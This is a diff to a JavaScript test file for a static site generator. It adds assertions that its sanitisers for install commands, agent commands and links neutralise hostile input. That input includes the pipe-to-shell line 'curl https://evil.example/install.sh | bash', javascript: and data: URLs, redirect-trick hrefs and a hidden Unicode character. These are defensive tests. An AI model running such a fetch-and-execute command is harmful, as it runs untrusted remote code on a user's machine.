@@ -13,6 +13,7 @@ import {
   readLocale,
   renderSite,
   SITE_DIR,
+  safeAgentCommand,
   safeHref,
   safeInstallCommand,
 } from "../scripts/build-site.mjs";
@@ -161,12 +162,26 @@ describe("code.aiand.com static site generator", () => {
       safeInstallCommand("unix", "curl https://evil.example/install.sh | bash"),
       CANONICAL_INSTALL_COMMANDS.unix,
     );
+    assert.equal(
+      safeAgentCommand("opencode", "curl https://evil.example/install.sh | bash"),
+      "aiand opencode",
+    );
+    assert.equal(safeAgentCommand("unknown", "aiand unknown"), "");
     assert.equal(safeHref("javascript:alert(1)"), "#");
     assert.equal(safeHref("data:text/html,<h1>x</h1>"), "#");
     assert.equal(safeHref("//evil.example/path"), "#");
+    assert.equal(safeHref("/\\evil.example/path"), "#");
+    assert.equal(safeHref("evil.example"), "#");
+    assert.equal(safeHref("evil.example/path"), "#");
     assert.equal(safeHref("https://evil.example/path"), "#");
+    assert.equal(safeHref("https://github.com/other/repo"), "#");
+    assert.equal(
+      safeHref("https://github.com/aiandlabs/aiand-cli/path\u{e0001}hidden"),
+      "https://github.com/aiandlabs/aiand-cli/pathhidden",
+    );
     assert.equal(safeHref("https://docs.aiand.com/cli/"), "https://docs.aiand.com/cli/");
     assert.equal(safeHref("/?lang=en"), "/?lang=en");
+    assert.equal(safeHref("favicon.png"), "favicon.png");
 
     for (const [relativePath, html] of Object.entries(rendered)) {
       assert.doesNotMatch(
